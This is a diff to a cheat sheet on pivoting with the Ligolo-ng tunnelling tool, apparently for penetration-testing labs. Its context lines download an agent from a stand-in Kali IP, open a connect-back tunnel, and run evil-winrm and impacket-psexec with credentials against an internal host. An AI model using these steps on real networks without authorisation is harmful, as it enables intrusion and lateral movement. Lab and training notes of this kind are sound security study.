@@ -76,6 +76,7 @@ iwr -Uri http://<KALI_IP>/agent.exe -OutFile C:\Windows\Temp\agent.exe
 ### 3. Run the agent (connects back to Kali)
 ```bash
 # Linux
+chmod +x agent
 /tmp/agent -connect <KALI_IP>:11601 -ignore-cert
 ```
 ```cmd
@@ -108,7 +109,7 @@ start
 
 ### 8. Use your tools natively — NO proxychains
 ```bash
-nmap -sT -Pn 10.4.249.64
+nmap -sT -Pn 10.4.249.64 #Always keep -Pn flag for clean scan
 curl http://10.4.249.64
 evil-winrm -i 10.4.249.64 -u user -p pass
 impacket-psexec user:pass@10.4.249.64
@@ -211,6 +212,12 @@ nmap -sT -Pn <internal_target>
 ```
 
 ---
+
+```bash
+#For Complete restart, due to machine revert, etc
+sudo ip link set ligolo down
+sudo ip link delete ligolo
+```
 
 ## Reference
 - Ligolo-ng GitHub: https://github.com/nicocha30/ligolo-ng
